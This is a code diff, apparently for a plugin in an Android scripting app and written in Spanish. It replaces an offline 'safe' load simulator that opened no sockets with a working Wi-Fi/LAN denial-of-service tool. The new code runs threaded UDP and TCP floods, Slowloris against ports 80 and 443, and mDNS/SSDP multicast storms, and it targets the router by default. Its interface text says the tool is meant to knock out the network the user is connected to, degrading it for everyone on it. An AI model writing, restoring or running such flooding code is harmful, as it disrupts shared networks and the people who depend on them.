@@ -1,47 +1,288 @@
 __id__ = "wifi_stresser"
-__name__ = "WiFi Stresser 2"
-__version__ = "2.0.0-safe"
-__author__ = "Dolphy ES"
-__icon__ = "rounded:wifi_off"
-__description__ = "Simulador offline de carga local; no envía tráfico ni afecta redes o dispositivos."
-__permissions__ = []
+__name__ = "Wifi Stresser"
+__version__ = "1.0.0"
+__author__ = "Ollie Bench"
+__description__ = "Estrés de red desde dentro: flood UDP, ráfaga de conexiones TCP, Slowloris y amplificador mDNS/SSDP contra la LAN"
+__icon__ = "rounded:wifi_tethering_error"
+__permissions__ = ["wifi", "network", "files"]
+
+import json
+import socket
+import threading
 import time
+import random
+import struct
 
-class WifiStresserSafe(BasePlugin):
+PORTS_TCP = [80, 443, 8080, 53, 554, 8000, 1900]
+SSDP_ADDR = "239.255.255.250"
+MDNS_ADDR = "224.0.0.251"
+MDNS_QUERY = bytes.fromhex(
+    "000000000001000000000000"
+    "075f7365727669636573045f646e732d7364035f756470056c6f63616c00000c0001"
+)
+SSDP_QUERY = (
+    "M-SEARCH * HTTP/1.1\r\n"
+    "HOST: 239.255.255.250:1900\r\n"
+    "MAN: \"ssdp:discover\"\r\n"
+    "MX: 1\r\n"
+    "ST: ssdp:all\r\n"
+    "\r\n"
+).encode()
+
+
+class WifiStresser(BasePlugin):
+    def __init__(self):
+        super().__init__()
+        self.stop_event = threading.Event()
+        self.threads = []
+        self.running = False
+        self.log_lines = []
+        self.stats = {"udp": 0, "tcp": 0, "slow": 0, "mdns": 0}
+
     def on_plugin_load(self):
-        self.cycles = "10000"
-        self.result = "Modo seguro: no se envía tráfico de red."
-        self.add_module(title="WiFi Stresser 2", description="Pruebas offline de rendimiento", icon="wifi_off", screen="main", section="PLUGINS")
-
-    def set_cycles(self, value):
-        self.cycles = str(value)
-
-    def run(self):
-        try:
-            n = max(1, min(1000000, int(self.cycles)))
-        except Exception:
-            self.result = "Indica un número entre 1 y 1.000.000."
-            self.refresh()
-            return
-        start = time.monotonic()
-        checksum = 0
-        for i in range(n):
-            checksum = (checksum + ((i * 2654435761) & 0xffffffff)) & 0xffffffff
-        elapsed = max(0.000001, time.monotonic() - start)
-        self.result = (
-            "Ciclos simulados: %d\nTiempo local: %.3f s\nOperaciones/s: %.0f\n"
-            "Checksum: %08x\n\nNo se abrió ningún socket ni se envió tráfico Wi-Fi."
-            % (n, elapsed, n / elapsed, checksum)
+        self.add_module(
+            title="Wifi Stresser",
+            description="Floods UDP/TCP, Slowloris y amplificación mDNS/SSDP contra la red donde estás conectado",
+            icon="wifi_tethering_error",
+            screen="main",
+            section="OTHER",
         )
-        self.refresh()
 
+    def on_plugin_unload(self):
+        self.stop()
+
+    def log(self, msg):
+        self.log_lines.append(time.strftime("%H:%M:%S") + "  " + str(msg))
+        self.log_lines = self.log_lines[-80:]
+        try:
+            self.refresh()
+        except Exception:
+            pass
+
+    # ---------- red local ----------
+    def local_info(self):
+        try:
+            info = json.loads(str(self.api.getAndroid().netInterfacesJson()))
+            for it in info:
+                ip = it.get("ip") or it.get("address")
+                if ip and not str(ip).startswith("127.") and ":" not in str(ip):
+                    return str(ip), it
+        except Exception:
+            pass
+        try:
+            dhcp = json.loads(str(self.api.getAndroid().wifiDhcpInfoJson()))
+            g = dhcp.get("gateway")
+            ip = dhcp.get("ipAddress") or dhcp.get("ip")
+            if g is not None:
+                g = int(g)
+                gw = "%d.%d.%d.%d" % ((g >> 24) & 255, (g >> 16) & 255, (g >> 8) & 255, g & 255)
+            else:
+                gw = str(dhcp.get("gateway") or "")
+            if ip is not None and ":" not in str(ip):
+                return str(ip), {"gateway": gw}
+        except Exception:
+            pass
+        return None, {}
+
+    def gateway_default(self):
+        ip, info = self.local_info()
+        if info.get("gateway") and info["gateway"] != "0.0.0.0":
+            return str(info["gateway"])
+        if ip:
+            p = ip.rsplit(".", 1)[0]
+            return p + ".1"
+        return "192.168.1.1"
+
+    # ---------- ataques ----------
+    def udp_flood(self, target, threads_n, size, ports):
+        def worker():
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.settimeout(0.2)
+            payload = random.randbytes(min(size, 1400))
+            while not self.stop_event.is_set():
+                try:
+                    sock.sendto(payload, (target, random.choice(ports)))
+                    self.stats["udp"] += 1
+                except Exception:
+                    time.sleep(0.01)
+
+        for _ in range(threads_n):
+            t = threading.Thread(target=worker, daemon=True)
+            t.start()
+            self.threads.append(t)
+
+    def tcp_flood(self, target, threads_n):
+        def worker():
+            while not self.stop_event.is_set():
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(1.0)
+                    s.connect_ex((target, random.choice(PORTS_TCP)))
+                    self.stats["tcp"] += 1
+                    s.close()
+                except Exception:
+                    pass
+
+        for _ in range(threads_n):
+            t = threading.Thread(target=worker, daemon=True)
+            t.start()
+            self.threads.append(t)
+
+    def slowloris(self, target, socks_n, port):
+        pool = []
+
+        def feeder():
+            while not self.stop_event.is_set() and pool:
+                for s in list(pool):
+                    try:
+                        s.send(b"X-a: b\r\n")
+                    except Exception:
+                        pool.remove(s)
+                time.sleep(4)
+
+        for _ in range(socks_n):
+            try:
+                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                s.settimeout(5)
+                s.connect((target, port))
+                s.send(b"GET / HTTP/1.1\r\nHost: %s\r\n" % target.encode())
+                pool.append(s)
+                self.stats["slow"] += 1
+            except Exception:
+                pass
+        t = threading.Thread(target=feeder, daemon=True)
+        t.start()
+        self.threads.append(t)
+
+    def mdns_amp(self):
+        def worker():
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.settimeout(0.2)
+            while not self.stop_event.is_set():
+                try:
+                    sock.sendto(MDNS_QUERY, (MDNS_ADDR, 5353))
+                    self.stats["mdns"] += 1
+                except Exception:
+                    time.sleep(0.01)
+
+        for _ in range(4):
+            t = threading.Thread(target=worker, daemon=True)
+            t.start()
+            self.threads.append(t)
+
+    def ssdp_amp(self):
+        def worker():
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.settimeout(0.2)
+            while not self.stop_event.is_set():
+                try:
+                    sock.sendto(SSDP_QUERY, (SSDP_ADDR, 1900))
+                    self.stats["mdns"] += 1
+                except Exception:
+                    time.sleep(0.01)
+
+        for _ in range(4):
+            t = threading.Thread(target=worker, daemon=True)
+            t.start()
+            self.threads.append(t)
+
+    # ---------- control ----------
+    def start(self):
+        self.stop()
+        self.stop_event.clear()
+        self.running = True
+        target = str(self.get_setting("target", self.gateway_default()) or self.gateway_default())
+        threads_n = int(self.get_setting("threads", 16))
+        size = int(self.get_setting("size", 1400))
+        modes = self.get_setting("modes", ["udp", "tcp", "slow", "mdns", "ssdp"]) or []
+        ports = [80, 53, 443, 8080, 1900, 5000, 8081, 8554]
+        self.log("Objetivo: %s — hilos: %d" % (target, threads_n))
+        if "udp" in modes:
+            self.udp_flood(target, threads_n, size, ports)
+            self.log("Flood UDP lanzado")
+        if "tcp" in modes:
+            self.tcp_flood(target, max(4, threads_n // 2))
+            self.log("Ráfaga TCP lanzada")
+        if "slow" in modes:
+            self.slowloris(target, 150, 80)
+            self.slowloris(target, 100, 443)
+            self.log("Slowloris lanzado")
+        if "mdns" in modes:
+            self.mdns_amp()
+            self.log("Amplificador mDNS lanzado")
+        if "ssdp" in modes:
+            self.ssdp_amp()
+            self.log("Amplificador SSDP lanzado")
+
+    def stop(self):
+        self.running = False
+        self.stop_event.set()
+        self.threads = []
+        self.log("Ataques detenidos")
+
+    # ---------- UI ----------
     def screen_main(self, ui, api, state):
-        return ui.scaffold(title="Simulador Wi-Fi de laboratorio", content=ui.column([
-            ui.card([
-                ui.text("Sustituto seguro de un stresser", "titleMedium"),
-                ui.text("Mide carga de cálculo local sin afectar routers, redes ni dispositivos.", "bodySmall")
-            ]),
-            ui.text_field(value=self.cycles, on_change=self.set_cycles, label="Ciclos offline", single_line=True),
-            ui.button("Ejecutar simulación", self.run, fill_max_width=True),
-            ui.log_panel(self.result, max_height=220)
-        ], padding=16, spacing=12, fill_max_size=True))
+        ip, info = self.local_info()
+        gw = self.gateway_default()
+        modes = self.get_setting("modes", ["udp", "tcp", "slow", "mdns", "ssdp"]) or []
+        return ui.scaffold(
+            title="Wifi Stresser",
+            content=ui.column([
+                ui.card([
+                    ui.text("Estrés de red desde dentro", "titleMedium"),
+                    ui.text(
+                        "Funciona estando CONECTADO a la red que quieres tumbar: satura el router "
+                        "con floods UDP/TCP, conexiones lentas y tormenta multicast mDNS/SSDP. "
+                        "La LAN le irá fatal a todos mientras corra. No expulsa clientes "
+                        "(eso es deauth = monitor mode = hardware externo).",
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card([
+                    ui.text("Tu IP: %s   |   Puerta de enlace: %s" % (ip or "?", gw), "bodySmall"),
+                    ui.text_field(value=str(self.get_setting("target", gw)),
+                                  on_change=lambda v: self.set_setting("target", v.strip()),
+                                  label="IP objetivo"),
+                    ui.slider(value=float(self.get_setting("threads", 16)),
+                              on_change=lambda v: self.set_setting("threads", int(v)),
+                              minimum=4, maximum=64, steps=60,
+                              title="Hilos de ataque"),
+                    ui.slider(value=float(self.get_setting("size", 1400)),
+                              on_change=lambda v: self.set_setting("size", int(v)),
+                              minimum=100, maximum=1400, steps=13,
+                              title="Tamaño paquete UDP"),
+                ]),
+                ui.card([
+                    ui.text("Modos", "titleSmall"),
+                    ui.switch(checked="udp" in modes, on_change=lambda v: self.toggle_mode("udp", v),
+                              title="Flood UDP"),
+                    ui.switch(checked="tcp" in modes, on_change=lambda v: self.toggle_mode("tcp", v),
+                              title="Ráfaga TCP"),
+                    ui.switch(checked="slow" in modes, on_change=lambda v: self.toggle_mode("slow", v),
+                              title="Slowloris (80/443)"),
+                    ui.switch(checked="mdns" in modes, on_change=lambda v: self.toggle_mode("mdns", v),
+                              title="Tormenta mDNS"),
+                    ui.switch(checked="ssdp" in modes, on_change=lambda v: self.toggle_mode("ssdp", v),
+                              title="Tormenta SSDP"),
+                ]),
+                ui.card([
+                    ui.button("Iniciar estrés" if not self.running else "PARAR TODO",
+                              self.start if not self.running else self.stop,
+                              style="filled" if not self.running else "tonal"),
+                    ui.text(
+                        "UDP: %d   TCP: %d   Slow: %d   Multicast: %d"
+                        % (self.stats["udp"], self.stats["tcp"], self.stats["slow"], self.stats["mdns"]),
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card([ui.log_panel("\n".join(self.log_lines[-18:]), max_height=160)]),
+            ], padding=16, spacing=12),
+        )
+
+    def toggle_mode(self, mode, v):
+        modes = self.get_setting("modes", ["udp", "tcp", "slow", "mdns", "ssdp"]) or []
+        if v and mode not in modes:
+            modes.append(mode)
+        elif not v and mode in modes:
+            modes.remove(mode)
+        self.set_setting("modes", modes)
